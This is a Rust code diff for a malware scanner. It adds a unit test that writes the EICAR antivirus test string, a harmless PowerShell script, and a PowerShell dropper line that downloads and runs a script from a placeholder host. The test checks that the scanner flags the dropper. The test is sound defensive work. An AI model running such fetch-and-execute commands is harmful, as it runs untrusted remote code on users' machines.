@@ -246,7 +246,7 @@ pub fn start_scan(
                 return;
             }
             let count = scanned.fetch_add(1, Ordering::Relaxed) + 1;
-            if count % 25 == 0 {
+            if count.is_multiple_of(25) {
                 let _ = app_handle.emit(
                     "scan:progress",
                     ScanProgressPayload {
@@ -625,4 +625,41 @@ pub fn spawn_ransomware_guard(app: AppHandle) {
             }
         }
     });
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    #[test]
+    fn evaluates_eicar_and_avoids_benign_script_false_positive() {
+        let dir = std::env::temp_dir().join("clearguard_scanner_test");
+        let _ = fs::create_dir_all(&dir);
+
+        let eicar_path = dir.join("eicar.txt");
+        fs::write(
+            &eicar_path,
+            b"X5O!P%@AP[4\\PZX54(P^)7CC)7}$EICAR-STANDARD-ANTIVIRUS-TEST-FILE!$H+H*",
+        )
+        .unwrap();
+        let res = evaluate_file(&eicar_path, None);
+        assert!(res.is_some());
+        assert_eq!(res.unwrap().1, "EICAR-Test-File");
+
+        let benign_ps1 = dir.join("benign.ps1");
+        fs::write(&benign_ps1, b"Write-Output 'Hello World'\nGet-Date").unwrap();
+        assert!(evaluate_file(&benign_ps1, None).is_none());
+
+        let dropper_ps1 = dir.join("dropper.ps1");
+        fs::write(
+            &dropper_ps1,
+            b"Invoke-Expression (New-Object Net.WebClient).DownloadString('http://example.invalid/p.ps1')",
+        )
+        .unwrap();
+        let dropper_res = evaluate_file(&dropper_ps1, None);
+        assert!(dropper_res.is_some());
+        assert_eq!(dropper_res.unwrap().1, "Heuristic.PowerShell.Dropper");
+
+        let _ = fs::remove_dir_all(&dir);
+    }
 }
